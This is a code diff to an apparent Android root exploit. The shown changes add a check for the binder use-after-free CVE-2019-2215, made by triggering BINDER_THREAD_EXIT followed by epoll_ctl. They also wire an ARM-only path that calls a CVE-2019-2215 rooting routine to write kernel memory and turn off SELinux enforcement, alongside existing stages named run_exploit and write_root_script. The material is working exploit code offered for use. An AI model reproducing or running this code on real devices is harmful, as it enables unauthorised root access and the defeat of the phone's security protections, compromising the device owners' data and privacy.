@@ -273,7 +273,7 @@ static int do_one_write(uintptr_t target, const char *desc, int mode, int leaf) 
   return routed;
 }
 
-static int check_selinux_off(void) {
+int check_selinux_off(void) {
   int efd = open("/sys/fs/selinux/enforce", O_RDONLY | O_CLOEXEC);
   if (efd < 0) {
     /* untrusted_app often cannot read enforce while SELinux is enforcing. */
@@ -788,7 +788,34 @@ static int verify_leaf_dir_stage(void *context) {
   return 0;
 }
 
+#include <sys/epoll.h>
+#include <sys/uio.h>
+#include <linux/android/binder.h>
+
+static void check_cve_2019_2215(void) {
+    int fd = open("/dev/binder", O_RDONLY);
+    if (fd < 0) {
+        pr_info("check_cve_2019_2215: cannot open /dev/binder\n");
+        return;
+    }
+    int epfd = epoll_create(1000);
+    int ret = ioctl(fd, BINDER_THREAD_EXIT, NULL);
+    pr_info("check_cve_2019_2215: BINDER_THREAD_EXIT ret=%d\n", ret);
+    
+    struct epoll_event event = { .events = EPOLLIN };
+    ret = epoll_ctl(epfd, EPOLL_CTL_ADD, fd, &event);
+    pr_info("check_cve_2019_2215: epoll_ctl ADD ret=%d errno=%d\n", ret, errno);
+    if (ret == 0) {
+        pr_success("check_cve_2019_2215: VULNERABLE! (epoll_ctl succeeded on freed binder thread)\n");
+    } else {
+        pr_warning("check_cve_2019_2215: NOT vulnerable or test failed\n");
+    }
+    close(epfd);
+    close(fd);
+}
+
 int run_exploit(int argc, char **argv) {
+  check_cve_2019_2215();
   (void)argc; (void)argv;
   disable_rseq_for_thread();
   set_unbuffer();
@@ -797,6 +824,7 @@ int run_exploit(int argc, char **argv) {
   init_runtime_paths();
   write_root_script();
 
+  signal(SIGSYS, SIG_IGN);
   if (!active_offsets && select_offsets() < 0) return 1;
 
   log_startup_context();
@@ -818,10 +846,19 @@ int run_exploit(int argc, char **argv) {
     if (!enforce_readable()) {
       pr_warning("SELinux enforce unreadable; assuming enforcing and running W1\n");
     }
-    TIMER("pre-W1 drain");
+#if defined(__arm__)
+    execute_cve_2019_2215_root();
+    selinux_ok = check_selinux_off();
+    if (!selinux_ok) {
+      pr_info("Retrying W1 via CVE-2019-2215...\n");
+      execute_cve_2019_2215_root();
+      selinux_ok = check_selinux_off();
+    }
+#else
     selinux_ok = retry_write_stage(
         "W1: SELinux", data_addr(SELINUX_ENFORCING), 1, 8, 100000,
         verify_selinux_stage, NULL, 0);
+#endif
     if (!selinux_ok) {
       pr_warning("Write 1 failed\n");
       return 1;
